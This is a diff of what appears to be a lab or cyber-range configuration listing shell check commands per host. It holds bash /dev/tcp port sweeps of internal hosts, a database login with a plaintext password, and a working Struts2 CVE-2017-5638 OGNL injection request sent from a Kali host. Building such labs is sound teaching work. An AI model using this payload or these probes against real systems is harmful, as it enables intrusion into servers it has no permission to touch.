@@ -85,7 +85,7 @@ EXTRA: dict[str, list[tuple[str, str, str]]] = {
         ("fw01", "ports inside, seen from the firewall", "for t in 'web01 8080' 'web01 22' 'db01 3306' 'DC01 88' 'DC01 389' 'DC01 445'; do set -- $t; timeout 4 bash -c \"</dev/tcp/$1/$2\" 2>/dev/null && echo \"$t open\" || echo \"$t closed\"; done"),
         ("web01", "ports inside, seen from the web server", "for t in 'fw01 80' 'db01 3306' 'db01 22' 'DC01 88' 'DC01 389' 'DC01 445'; do set -- $t; timeout 4 bash -c \"</dev/tcp/$1/$2\" 2>/dev/null && echo \"$t open\" || echo \"$t closed\"; done"),
         ("web01", "the web shop", "ls -l /opt/tomcat/webapps/showcase/WEB-INF/lib/ | grep -i struts2-core; ps -eo user,args | grep -i [t]omcat | cut -c1-160"),
-        ("db01", "database rights", "mysql -t -e \"SELECT user, host FROM mysql.user; SHOW GRANTS FOR 'shop'@'%'; SHOW TABLES FROM shop\""),
+        ("web01", "what the shop's database login may do", "MYSQL_PWD=Shop-Reader-19 mysql -h db01 -u shop -t -e \"SHOW GRANTS; SHOW TABLES FROM shop\""),
         ("kali", "answer of the hole CVE-2017-5638", "curl -s -m 40 -o /dev/null -D - -H \"Content-Type: %{#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse'].addHeader('X-Lab',40+2)}.multipart/form-data\" http://fw01/showcase/index.action"),
     ],
     "telecom-ad-rts": [
